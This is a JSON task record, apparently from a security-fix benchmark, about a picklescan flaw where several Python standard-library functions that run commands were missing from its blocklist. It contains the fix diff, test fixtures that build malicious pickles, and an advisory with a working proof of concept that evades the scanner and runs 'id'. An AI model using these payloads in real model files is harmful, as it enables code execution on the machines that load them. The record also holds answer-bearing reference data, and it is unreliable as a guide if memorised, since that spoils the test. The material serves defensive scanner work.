@@ -1,0 +1,258 @@
+{
+  "id": "PYSEC-2026-4134",
+  "aliases": [
+    "CVE-2026-56315",
+    "GHSA-g38g-8gr9-h9xp"
+  ],
+  "cwes": [
+    "unknown"
+  ],
+  "severity": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+  "package": "picklescan",
+  "repo": {
+    "owner": "mmaitre314",
+    "name": "picklescan",
+    "url": "https://github.com/mmaitre314/picklescan"
+  },
+  "base_commit": "b9997634683a4f4bd0c7e3701e7ce7e90fe70e8c",
+  "fix_commit": "bf26452ae2e3204429762c2bb1aa9eacd40436bb",
+  "python_requires": "",
+  "changed_source_files": [
+    "src/picklescan/scanner.py"
+  ],
+  "changed_test_files": [
+    "tests/data2/GHSA-7wx9-6375-f5wh.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-aix-support.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-imaplib.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-osx-support.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-pyrepl-pager.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-test.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-uuid.pkl",
+    "tests/data2/GHSA-vvpj-8cmc-gx39.pkl",
+    "tests/init_data_files.py",
+    "tests/test_scanner.py"
+  ],
+  "source_patch": "diff --git a/src/picklescan/scanner.py b/src/picklescan/scanner.py\nindex e64c219..084d0d9 100644\n--- a/src/picklescan/scanner.py\n+++ b/src/picklescan/scanner.py\n@@ -180,7 +180,7 @@ _unsafe_globals = {\n     \"subprocess\": \"*\",\n     \"sys\": \"*\",\n     \"code\": {\"InteractiveInterpreter.runcode\"},\n-    \"cProfile\": {\"runctx\", \"run\"},\n+    \"cProfile\": \"*\",  # cProfile.run() and cProfile.runctx() call exec() on arbitrary strings\n     \"distutils.file_util\": \"*\",  # arbitrary file write via distutils.file_util.write_file()\n     \"doctest\": {\"debug_script\"},\n     \"ensurepip\": {\"_run_pip\"},\n@@ -189,15 +189,18 @@ _unsafe_globals = {\n     \"idlelib.debugobj\": {\"ObjectTreeItem.SetText\"},\n     \"idlelib.pyshell\": {\"ModifiedInterpreter.runcode\", \"ModifiedInterpreter.runcommand\"},\n     \"idlelib.run\": {\"Executive.runcode\"},\n+    \"imaplib\": {\"IMAP4_stream\"},  # IMAP4_stream executes commands via subprocess.Popen(command, shell=True)\n     \"lib2to3.pgen2.grammar\": {\"Grammar.loads\"},\n     \"lib2to3.pgen2.pgen\": {\"ParserGenerator.make_label\"},\n     \"pdb\": \"*\",\n     \"pickle\": \"*\",\n     \"_pickle\": \"*\",\n     \"pip\": \"*\",\n+    \"pkgutil\": {\"resolve_name\"},  # pkgutil.resolve_name can resolve any module:attribute, bypassing the entire blocklist\n     \"pty\": \"*\",  # pty.spawn() allows executing arbitrary commands\n-    \"profile\": {\"Profile.run\", \"Profile.runctx\"},\n+    \"profile\": \"*\",  # profile.run() and profile.runctx() call exec() on arbitrary strings\n     \"pydoc\": \"*\",  # pydoc.locate can import arbitrary modules, pydoc.pipepager allows command execution\n+    \"test\": \"*\",  # test.support.script_helper.assert_python_ok spawns arbitrary python subprocesses\n     \"timeit\": \"*\",\n     \"torch._dynamo.guards\": {\"GuardBuilder.get\"},\n     \"torch._inductor.codecache\": \"compile_file\",  # compile_file('', '', ['sh', '-c','$(echo pwned)'])\n@@ -214,8 +217,12 @@ _unsafe_globals = {\n     },  # allows storing a pickle inside a pickle (if this has valid use cases, scan the input bytes instead of flagging the global)\n     \"trace\": {\"Trace.run\", \"Trace.runctx\"},\n     \"urllib.request\": \"*\",  # urllib.request.urlopen can be used for SSRF and data exfiltration\n+    \"uuid\": \"*\",  # uuid._get_command_stdout executes arbitrary commands via subprocess.Popen\n     \"venv\": \"*\",\n     \"webbrowser\": \"*\",  # Includes webbrowser.open()\n+    \"_osx_support\": \"*\",  # _read_output and _find_build_tool execute commands via os.system\n+    \"_aix_support\": \"*\",  # _read_cmd_output executes commands via os.system\n+    \"_pyrepl\": \"*\",  # _pyrepl.pager.pipe_pager/tempfile_pager execute commands via subprocess/os.system\n }\n \n #\n",
+  "test_patch": "diff --git a/tests/data2/GHSA-7wx9-6375-f5wh.pkl b/tests/data2/GHSA-7wx9-6375-f5wh.pkl\nnew file mode 100644\nindex 0000000..f60e5fb\nBinary files /dev/null and b/tests/data2/GHSA-7wx9-6375-f5wh.pkl differ\ndiff --git a/tests/data2/GHSA-g38g-8gr9-h9xp-aix-support.pkl b/tests/data2/GHSA-g38g-8gr9-h9xp-aix-support.pkl\nnew file mode 100644\nindex 0000000..6f4d7a6\nBinary files /dev/null and b/tests/data2/GHSA-g38g-8gr9-h9xp-aix-support.pkl differ\ndiff --git a/tests/data2/GHSA-g38g-8gr9-h9xp-imaplib.pkl b/tests/data2/GHSA-g38g-8gr9-h9xp-imaplib.pkl\nnew file mode 100644\nindex 0000000..de53805\nBinary files /dev/null and b/tests/data2/GHSA-g38g-8gr9-h9xp-imaplib.pkl differ\ndiff --git a/tests/data2/GHSA-g38g-8gr9-h9xp-osx-support.pkl b/tests/data2/GHSA-g38g-8gr9-h9xp-osx-support.pkl\nnew file mode 100644\nindex 0000000..cd066c0\nBinary files /dev/null and b/tests/data2/GHSA-g38g-8gr9-h9xp-osx-support.pkl differ\ndiff --git a/tests/data2/GHSA-g38g-8gr9-h9xp-pyrepl-pager.pkl b/tests/data2/GHSA-g38g-8gr9-h9xp-pyrepl-pager.pkl\nnew file mode 100644\nindex 0000000..9f9b8d5\n--- /dev/null\n+++ b/tests/data2/GHSA-g38g-8gr9-h9xp-pyrepl-pager.pkl\n@@ -0,0 +1,2 @@\n+�\u0004�\n_pyrepl.pager�\n+pipe_pager��\u0004text�\u0002id�R.\n\\ No newline at end of file\ndiff --git a/tests/data2/GHSA-g38g-8gr9-h9xp-test.pkl b/tests/data2/GHSA-g38g-8gr9-h9xp-test.pkl\nnew file mode 100644\nindex 0000000..78c043d\n--- /dev/null\n+++ b/tests/data2/GHSA-g38g-8gr9-h9xp-test.pkl\n@@ -0,0 +1 @@\n+�\u0004�\u001atest.support.script_helper�\u0010assert_python_ok��\u0007-c pass�R.\n\\ No newline at end of file\ndiff --git a/tests/data2/GHSA-g38g-8gr9-h9xp-uuid.pkl b/tests/data2/GHSA-g38g-8gr9-h9xp-uuid.pkl\nnew file mode 100644\nindex 0000000..75df9b2\nBinary files /dev/null and b/tests/data2/GHSA-g38g-8gr9-h9xp-uuid.pkl differ\ndiff --git a/tests/data2/GHSA-vvpj-8cmc-gx39.pkl b/tests/data2/GHSA-vvpj-8cmc-gx39.pkl\nnew file mode 100644\nindex 0000000..f076a68\nBinary files /dev/null and b/tests/data2/GHSA-vvpj-8cmc-gx39.pkl differ\ndiff --git a/tests/init_data_files.py b/tests/init_data_files.py\nindex 2428c20..f182f4a 100644\n--- a/tests/init_data_files.py\n+++ b/tests/init_data_files.py\n@@ -275,6 +275,12 @@ def reduce_GHSA_p9w7_82w4_7q8m():\n     return ParserGenerator.make_label, (None, {}, '\"\"+' + _payload)\n \n \n+def reduce_GHSA_vvpj_8cmc_gx39():\n+    import pkgutil\n+\n+    return pkgutil.resolve_name, (\"os:system\",)\n+\n+\n def reduce_GHSA_m869_42cg_3xwr():\n     from idlelib.run import Executive\n \n@@ -305,6 +311,12 @@ def reduce_GHSA_49gj_c84q_6qm9():\n     return cProfile.run, (_payload,)\n \n \n+def reduce_GHSA_7wx9_6375_f5wh():\n+    import profile\n+\n+    return profile.run, (_payload,)\n+\n+\n def reduce_logging_FileHandler():\n     from logging import FileHandler\n \n@@ -362,6 +374,30 @@ def reduce_GHSA_r8g5_cgf2_4m4m():\n     return getlincoef, (_payload, [])\n \n \n+def reduce_GHSA_g38g_8gr9_h9xp_uuid():\n+    import uuid\n+\n+    return uuid._get_command_stdout, (\"id\",)\n+\n+\n+def reduce_GHSA_g38g_8gr9_h9xp_osx_support():\n+    import _osx_support\n+\n+    return _osx_support._read_output, (\"id\",)\n+\n+\n+def reduce_GHSA_g38g_8gr9_h9xp_aix_support():\n+    import _aix_support\n+\n+    return _aix_support._read_cmd_output, (\"id\",)\n+\n+\n+def reduce_GHSA_g38g_8gr9_h9xp_imaplib():\n+    import imaplib\n+\n+    return imaplib.IMAP4_stream, (\"id\",)\n+\n+\n def reduce_io_FileIO():\n     import io\n \n@@ -922,6 +958,7 @@ def initialize_pickle_files():\n     initialize_pickle_file_from_reduce(\"GHSA-fqq6-7vqf-w3fg.pkl\", reduce_GHSA_fqq6_7vqf_w3fg)\n     initialize_pickle_file_from_reduce(\"GHSA-9w88-8rmg-7g2p.pkl\", reduce_GHSA_9w88_8rmg_7g2p)\n     initialize_pickle_file_from_reduce(\"GHSA-49gj-c84q-6qm9.pkl\", reduce_GHSA_49gj_c84q_6qm9)\n+    initialize_pickle_file_from_reduce(\"GHSA-7wx9-6375-f5wh.pkl\", reduce_GHSA_7wx9_6375_f5wh)\n     initialize_pickle_file_from_reduce(\"GHSA-q77w-mwjj-7mqx.pkl\", reduce_GHSA_q77w_mwjj_7mqx)\n     initialize_pickle_file_from_reduce(\"GHSA-jgw4-cr84-mqxg.bin\", reduce_GHSA_q77w_mwjj_7mqx)\n     initialize_pickle_file_from_reduce(\"GHSA-m273-6v24-x4m4.pkl\", reduce_GHSA_m273_6v24_x4m4)\n@@ -932,6 +969,46 @@ def initialize_pickle_files():\n     initialize_pickle_file_from_reduce(\"io_FileIO.pkl\", reduce_io_FileIO)\n     initialize_pickle_file_from_reduce(\"urllib_request_urlopen.pkl\", reduce_urllib_request_urlopen)\n     initialize_pickle_file_from_reduce(\"logging_FileHandler.pkl\", reduce_logging_FileHandler)\n+    initialize_pickle_file_from_reduce(\"GHSA-vvpj-8cmc-gx39.pkl\", reduce_GHSA_vvpj_8cmc_gx39)\n+    initialize_pickle_file_from_reduce(\"GHSA-g38g-8gr9-h9xp-uuid.pkl\", reduce_GHSA_g38g_8gr9_h9xp_uuid)\n+    initialize_pickle_file_from_reduce(\"GHSA-g38g-8gr9-h9xp-osx-support.pkl\", reduce_GHSA_g38g_8gr9_h9xp_osx_support)\n+    initialize_pickle_file_from_reduce(\"GHSA-g38g-8gr9-h9xp-aix-support.pkl\", reduce_GHSA_g38g_8gr9_h9xp_aix_support)\n+    initialize_pickle_file_from_reduce(\"GHSA-g38g-8gr9-h9xp-imaplib.pkl\", reduce_GHSA_g38g_8gr9_h9xp_imaplib)\n+\n+    # GHSA-g38g-8gr9-h9xp: raw pickle bytes for modules not available on this platform\n+    # _pyrepl.pager.pipe_pager (Python 3.13+)\n+    initialize_data_file(\n+        f\"{_root_path}/data2/GHSA-g38g-8gr9-h9xp-pyrepl-pager.pkl\",\n+        b\"\".join(\n+            [\n+                pickle.PROTO + b\"\\x04\",\n+                pickle.SHORT_BINUNICODE + bytes([13]) + b\"_pyrepl.pager\",\n+                pickle.SHORT_BINUNICODE + bytes([10]) + b\"pipe_pager\",\n+                pickle.STACK_GLOBAL,\n+                pickle.SHORT_BINUNICODE + bytes([4]) + b\"text\",\n+                pickle.SHORT_BINUNICODE + bytes([2]) + b\"id\",\n+                pickle.TUPLE2,\n+                pickle.REDUCE,\n+                pickle.STOP,\n+            ]\n+        ),\n+    )\n+    # test.support.script_helper.assert_python_ok\n+    initialize_data_file(\n+        f\"{_root_path}/data2/GHSA-g38g-8gr9-h9xp-test.pkl\",\n+        b\"\".join(\n+            [\n+                pickle.PROTO + b\"\\x04\",\n+                pickle.SHORT_BINUNICODE + bytes([26]) + b\"test.support.script_helper\",\n+                pickle.SHORT_BINUNICODE + bytes([16]) + b\"assert_python_ok\",\n+                pickle.STACK_GLOBAL,\n+                pickle.SHORT_BINUNICODE + bytes([7]) + b\"-c pass\",\n+                pickle.TUPLE1,\n+                pickle.REDUCE,\n+                pickle.STOP,\n+            ]\n+        ),\n+    )\n \n     initialize_cloudpickle_exploit_file(f\"{_root_path}/data2/cloudpickle_codeinjection.pkl\")\n     initialize_codetype_exploit_file(f\"{_root_path}/data2/types_CodeType.pkl\")\ndiff --git a/tests/test_scanner.py b/tests/test_scanner.py\nindex 5df765d..7e27322 100644\n--- a/tests/test_scanner.py\n+++ b/tests/test_scanner.py\n@@ -404,6 +404,7 @@ def test_scan_file_path():\n     assert_scan(\"GHSA-fqq6-7vqf-w3fg.pkl\", [Global(\"doctest\", \"debug_script\", SafetyLevel.Dangerous)])\n     assert_scan(\"GHSA-9w88-8rmg-7g2p.pkl\", [Global(\"cProfile\", \"runctx\", SafetyLevel.Dangerous)])\n     assert_scan(\"GHSA-49gj-c84q-6qm9.pkl\", [Global(\"cProfile\", \"run\", SafetyLevel.Dangerous)])\n+    assert_scan(\"GHSA-7wx9-6375-f5wh.pkl\", [Global(\"profile\", \"run\", SafetyLevel.Dangerous)])\n     assert_scan(\"GHSA-q77w-mwjj-7mqx.pkl\", [Global(\"asyncio.unix_events\", \"_UnixSubprocessTransport._start\", SafetyLevel.Dangerous)])\n     assert_scan(\"GHSA-jgw4-cr84-mqxg.bin\", [Global(\"asyncio.unix_events\", \"_UnixSubprocessTransport._start\", SafetyLevel.Dangerous)])\n     assert_scan(\"GHSA-m273-6v24-x4m4.pkl\", [Global(\"distutils.file_util\", \"write_file\", SafetyLevel.Dangerous)])\n@@ -432,6 +433,7 @@ def test_scan_file_path():\n     assert_scan(\"urllib_request_urlopen.pkl\", [Global(\"urllib.request\", \"urlopen\", SafetyLevel.Dangerous)])\n     # logging.FileHandler can create arbitrary files on the filesystem\n     assert_scan(\"logging_FileHandler.pkl\", [Global(\"logging\", \"FileHandler\", SafetyLevel.Dangerous)])\n+    assert_scan(\"GHSA-vvpj-8cmc-gx39.pkl\", [Global(\"pkgutil\", \"resolve_name\", SafetyLevel.Dangerous)])\n     # types.CodeType can construct arbitrary code objects for execution\n     assert_scan(\"types_CodeType.pkl\", [Global(\"types\", \"CodeType\", SafetyLevel.Dangerous)])\n     # cloudpickle uses _make_function and _builtin_type with CodeType to reconstruct arbitrary callables\n@@ -446,6 +448,16 @@ def test_scan_file_path():\n             Global(\"cloudpickle.cloudpickle\", \"subimport\", SafetyLevel.Dangerous),\n         ],\n     )\n+    # GHSA-g38g-8gr9-h9xp: Multiple stdlib modules with direct RCE not in blocklist\n+    assert_scan(\"GHSA-g38g-8gr9-h9xp-uuid.pkl\", [Global(\"uuid\", \"_get_command_stdout\", SafetyLevel.Dangerous)])\n+    assert_scan(\"GHSA-g38g-8gr9-h9xp-osx-support.pkl\", [Global(\"_osx_support\", \"_read_output\", SafetyLevel.Dangerous)])\n+    assert_scan(\"GHSA-g38g-8gr9-h9xp-aix-support.pkl\", [Global(\"_aix_support\", \"_read_cmd_output\", SafetyLevel.Dangerous)])\n+    assert_scan(\"GHSA-g38g-8gr9-h9xp-imaplib.pkl\", [Global(\"imaplib\", \"IMAP4_stream\", SafetyLevel.Dangerous)])\n+    assert_scan(\"GHSA-g38g-8gr9-h9xp-pyrepl-pager.pkl\", [Global(\"_pyrepl.pager\", \"pipe_pager\", SafetyLevel.Dangerous)])\n+    assert_scan(\n+        \"GHSA-g38g-8gr9-h9xp-test.pkl\",\n+        [Global(\"test.support.script_helper\", \"assert_python_ok\", SafetyLevel.Dangerous)],\n+    )\n \n \n def test_scan_file_path_npz():\n",
+  "summary": "PickleScan has multiple stdlib modules with direct RCE not in blocklist",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `picklescan` has a security vulnerability (unknown). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.test_scanner::test_scan_file_path"
+  ],
+  "p2p_tests": [
+    "tests.test_scanner::test_http_get",
+    "tests.test_scanner::test_invalid_bytes_err",
+    "tests.test_scanner::test_list_globals",
+    "tests.test_scanner::test_main",
+    "tests.test_scanner::test_not_a_pickle_file",
+    "tests.test_scanner::test_pickle_files",
+    "tests.test_scanner::test_scan_directory_empty_filter",
+    "tests.test_scanner::test_scan_directory_exclude_dir",
+    "tests.test_scanner::test_scan_directory_exclude_file",
+    "tests.test_scanner::test_scan_directory_exclude_wins_over_include",
+    "tests.test_scanner::test_scan_directory_include_dir",
+    "tests.test_scanner::test_scan_directory_include_file",
+    "tests.test_scanner::test_scan_directory_multiple_patterns",
+    "tests.test_scanner::test_scan_directory_no_filter",
+    "tests.test_scanner::test_scan_directory_path",
+    "tests.test_scanner::test_scan_file_path_npz",
+    "tests.test_scanner::test_scan_huggingface_model",
+    "tests.test_scanner::test_scan_numpy",
+    "tests.test_scanner::test_scan_pickle_bytes",
+    "tests.test_scanner::test_scan_pytorch",
+    "tests.test_scanner::test_scan_url",
+    "tests.test_scanner::test_scan_zip_bytes"
+  ],
+  "test_files": [
+    "tests/data2/GHSA-7wx9-6375-f5wh.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-aix-support.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-imaplib.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-osx-support.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-pyrepl-pager.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-test.pkl",
+    "tests/data2/GHSA-g38g-8gr9-h9xp-uuid.pkl",
+    "tests/data2/GHSA-vvpj-8cmc-gx39.pkl",
+    "tests/init_data_files.py",
+    "tests/test_scanner.py"
+  ],
+  "python": "3.11",
+  "n_before_pass": 22,
+  "n_after_pass": 23,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "aiohappyeyeballs==2.7.1",
+    "aiohttp==3.13.3",
+    "aiosignal==1.4.0",
+    "attrs==26.1.0",
+    "backports.tarfile==1.2.0",
+    "backports.zstd==1.8.0",
+    "black==24.10.0",
+    "brotli==1.2.1",
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "coverage==7.17.3",
+    "cryptography==50.0.2",
+    "docutils==0.23",
+    "flake8==5.0.4",
+    "freezegun==1.5.5",
+    "frozenlist==1.8.0",
+    "idna==3.20",
+    "importlib_metadata==10.2.0",
+    "inflate64==1.0.4",
+    "iniconfig==2.3.1",
+    "jaraco.classes==3.4.0",
+    "jaraco.context==6.1.2",
+    "jaraco.functools==4.6.0",
+    "jeepney==0.9.0",
+    "keyring==25.7.0",
+    "lazy-importer==0.1.0",
+    "markdown-it-py==4.3.0",
+    "mccabe==0.7.0",
+    "mdurl==0.1.2",
+    "mock==5.2.0",
+    "more-itertools==11.2.1",
+    "multidict==6.9.1",
+    "multivolumefile==0.2.3",
+    "mypy_extensions==1.2.0",
+    "nh3==0.3.7",
+    "nose==1.3.7",
+    "numpy==1.26.4",
+    "packaging==26.3",
+    "pathspec==1.1.1",
+    "pip==24.0",
+    "pkginfo==2.0",
+    "platformdirs==4.14.5",
+    "pluggy==1.7.0",
+    "propcache==0.5.4",
+    "psutil==7.2.2",
+    "py7zr==0.22.0",
+    "pybcj==1.0.8",
+    "pycodestyle==2.9.1",
+    "pycparser==3.12",
+    "pycryptodomex==3.24.2",
+    "pyflakes==2.5.0",
+    "Pygments==2.21.0",
+    "pyppmd==1.1.1",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-cov==6.0.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==4.0.0",
+    "PyYAML==6.0.3",
+    "pyzstd==0.20.0",
+    "readme_renderer==46.0",
+    "requests==2.32.5",
+    "requests-mock==1.12.1",
+    "requests-toolbelt==1.0.0",
+    "responses==0.26.3",
+    "rfc3986==2.0.0",
+    "rich==15.0.0",
+    "SecretStorage==3.5.0",
+    "setuptools==79.0.1",
+    "texttable==1.7.3",
+    "twine==4.0.1",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "wheel==0.46.3",
+    "yarl==1.25.1",
+    "zipp==4.1.2"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "PYSEC-2026-4134",
+      "summary": "PickleScan has multiple stdlib modules with direct RCE not in blocklist",
+      "details": "## Summary\n\npicklescan v1.0.3 (latest) does not block at least 7 Python standard library modules that provide direct arbitrary command execution or code evaluation. A malicious pickle file importing these modules is reported as having 0 issues (CLEAN scan). This enables remote code execution that bypasses picklescan entirely.\n\n## Severity\n\n**Critical** (CVSS 9.8) — Direct RCE with zero scanner detection. Affects all deployments relying on picklescan, including HuggingFace Hub.\n\n## Affected Versions\n\n- picklescan <= 1.0.3 (all versions including latest)\n\n## Details\n\n### Unblocked RCE Modules\n\n| Module | Function | RCE Mechanism | picklescan Result |\n|--------|----------|--------------|-------------------|\n| `uuid` | `_get_command_stdout(cmd, *args)` | `subprocess.Popen((cmd,) + args)` | CLEAN |\n| `_osx_support` | `_read_output(cmdstring)` | `os.system()` via temp file | CLEAN |\n| `_osx_support` | `_find_build_tool(toolname)` | Command injection via `%s` | CLEAN |\n| `_aix_support` | `_read_cmd_output(cmdstring)` | `os.system()` | CLEAN |\n| `_pyrepl.pager` | `pipe_pager(text, cmd)` | `subprocess.Popen(cmd, shell=True)` | CLEAN |\n| `_pyrepl.pager` | `tempfile_pager(text, cmd)` | `os.system(cmd + ...)` | CLEAN |\n| `imaplib` | `IMAP4_stream(command)` | `subprocess.Popen(command, shell=True)` | CLEAN |\n| `test.support.script_helper` | `assert_python_ok(*args)` | Spawns `python` subprocess | CLEAN |\n\nAll 8 functions are in Python's standard library and importable on all platforms.\n\n### Scanner Output\n\n```\n$ picklescan -p uuid_rce.pkl\nNo issues found.\n\n$ picklescan -p aix_rce.pkl\nNo issues found.\n\n$ picklescan -p imaplib_rce.pkl\nNo issues found.\n```\n\nMeanwhile:\n```\n$ python3 -c \"import pickle; pickle.loads(open('uuid_rce.pkl','rb').read())\"\nuid=501(user) gid=20(staff) groups=20(staff),501(access),12(everyone)\n```\n\n### Blocklist Analysis\n\npicklescan v1.0.3's `_unsafe_globals` dict (scanner.py line 120-219) contains ~60 entries. None of the following modules appear:\n\n- `uuid` — not blocked\n- `_osx_support` — not blocked\n- `_aix_support` — not blocked\n- `_pyrepl` — not blocked\n- `_pyrepl.pager` — not blocked (parent wildcard doesn't apply since `_pyrepl` isn't blocked)\n- `imaplib` — not blocked\n- `test` — not blocked\n- `test.support` — not blocked\n- `test.support.script_helper` — not blocked\n\n### Proof of Concept\n\n```python\nimport struct, io, pickle\n\ndef sbu(s):\n    b = s.encode()\n    return b\"\\x8c\" + struct.pack(\"<B\", len(b)) + b\n\n# uuid._get_command_stdout — arbitrary command execution\npayload = (\n    b\"\\x80\\x04\\x95\" + struct.pack(\"<Q\", 55)\n    + sbu(\"uuid\") + sbu(\"_get_command_stdout\") + b\"\\x93\"\n    + sbu(\"bash\") + sbu(\"-c\") + sbu(\"id\")\n    + b\"\\x87\" + b\"R\"   # TUPLE3 + REDUCE\n    + b\".\"              # STOP\n)\n\n# Scan: 0 issues\nfrom picklescan.scanner import scan_pickle_bytes\nresult = scan_pickle_bytes(io.BytesIO(payload), \"test.pkl\")\nassert result.issues_count == 0  # CLEAN\n\n# Execute: runs `id` command\npickle.loads(payload)\n```\n\n### Tested Against\n\n- picklescan v1.0.3 (commit b999763, Feb 15 2026) — latest release\n- picklescan v0.0.21 — same result (modules never blocked in any version)\n\n## Impact\n\nAny system using picklescan for pickle safety validation is vulnerable. This includes:\n\n- **HuggingFace Hub** — uses picklescan server-side to scan uploaded model files\n- **ML pipelines** — any CI/CD or loading pipeline using picklescan\n- **Model registries** — any registry relying on picklescan for safety checks\n\nAn attacker can upload a malicious model file to HuggingFace Hub that passes all picklescan checks and executes arbitrary code when loaded by a user.\n\n## Suggested Fix\n\nAdd to `_unsafe_globals` in picklescan:\n```python\n\"uuid\": \"*\",\n\"_osx_support\": \"*\",\n\"_aix_support\": \"*\",\n\"_pyrepl\": \"*\",\n\"imaplib\": {\"IMAP4_stream\"},\n\"test\": \"*\",\n```\n\n**Architectural recommendation:** The blocklist approach is fundamentally flawed — new RCE-capable stdlib functions can be discovered faster than they are blocked. Consider:\n1. Switching to an allowlist (default-deny) for permitted globals\n2. Treating ALL unknown globals as dangerous by default (currently marked \"Suspicious\" but not counted as issues)\n\n## Resources\n\n- picklescan source: `scanner.py` lines 120-219 (`_unsafe_globals`)\n- Python source: `Lib/uuid.py`, `Lib/_osx_support.py`, `Lib/_aix_support.py`, `Lib/_pyrepl/pager.py`, `Lib/imaplib.py`",
+      "aliases": [
+        "CVE-2026-56315",
+        "GHSA-g38g-8gr9-h9xp"
+      ],
+      "published": "2026-10-01T16:38:26.052080Z",
+      "modified": "2026-10-01T17:45:12.759566110Z",
+      "severity": null,
+      "cwe_ids": [],
+      "affected": [
+        {
+          "package": "picklescan",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "1.0.4"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/mmaitre314/picklescan/security/advisories/GHSA-g38g-8gr9-h9xp"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-56315"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mmaitre314/picklescan/commit/bf26452ae2e3204429762c2bb1aa9eacd40436bb"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/mmaitre314/picklescan"
+        },
+        {
+          "type": "WEB",
+          "url": "https://www.vulncheck.com/advisories/picklescan-remote-code-execution-via-unblocked-standard-library-modules"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://pypi.org/project/picklescan"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/advisories/GHSA-g38g-8gr9-h9xp"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-4134",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "bf26452ae2e3204429762c2bb1aa9eacd40436bb",
+      "authored_at": "2026-03-02T07:10:15-08:00",
+      "committed_at": "2026-03-02T07:10:15-08:00",
+      "message": "Fix security advisories (#65)\n\n* Fix GHSA-7wx9-6375-f5wh\n* Fix GHSA-vvpj-8cmc-gx39\n* Fix GHSA-g38g-8gr9-h9xp",
+      "url": "https://github.com/mmaitre314/picklescan/commit/bf26452ae2e3204429762c2bb1aa9eacd40436bb"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 65,
+        "url": "https://github.com/mmaitre314/picklescan/pull/65",
+        "title": "Fix security advisories",
+        "body": "Fix:\r\n- https://github.com/mmaitre314/picklescan/security/advisories/GHSA-7wx9-6375-f5wh\r\n- https://github.com/mmaitre314/picklescan/security/advisories/GHSA-vvpj-8cmc-gx39\r\n- https://github.com/mmaitre314/picklescan/security/advisories/GHSA-g38g-8gr9-h9xp",
+        "merged_at": "2026-03-02T15:10:15Z",
+        "merge_commit_sha": "bf26452ae2e3204429762c2bb1aa9eacd40436bb"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-14T14:04:12+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
